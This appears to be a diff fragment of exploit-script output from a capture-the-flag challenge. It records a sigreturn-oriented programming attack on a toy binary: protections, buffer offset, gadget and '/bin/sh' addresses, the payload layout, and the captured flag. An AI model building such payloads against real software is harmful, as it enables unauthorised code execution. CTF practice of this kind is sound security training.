@@ -1,0 +1,6 @@
+    protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
+    disassembly: 4011e8:	lea    rax,[rbp-0x20]  ->  buffer at rbp-0x20
+    pop rax; ret / syscall; ret / '/bin/sh': 0x4011c5 / 0x4011c7 / 0x402008
+[*] Payload: 40 bytes padding + pop rax + 15 + syscall + frame (304 bytes)
+    shell output: b'FLAG{sigreturn_sets_every_register}\n'
+[+] FLAG: FLAG{sigreturn_sets_every_register}
